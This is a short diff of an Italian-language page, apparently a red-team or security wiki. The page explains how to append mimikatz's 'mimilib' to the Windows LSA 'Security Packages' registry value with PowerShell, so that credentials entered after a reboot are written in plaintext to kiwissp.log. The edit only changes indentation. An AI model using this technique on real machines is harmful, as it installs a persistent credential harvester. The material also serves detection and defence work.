@@ -19,7 +19,7 @@ Un valore esistente tipico può contenere pacchetti come `kerberos`, `msv1_0`, `
 Aggiungi `mimilib` in coda senza sostituire i pacchetti esistenti:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Dopo un riavvio, il pacchetto viene caricato in LSA e le credenziali acquisite successivamente vengono scritte in `C:\Windows\System32\kiwissp.log` da questa implementazione.<sup>[[2]](#references)[[3]](#references)</sup>
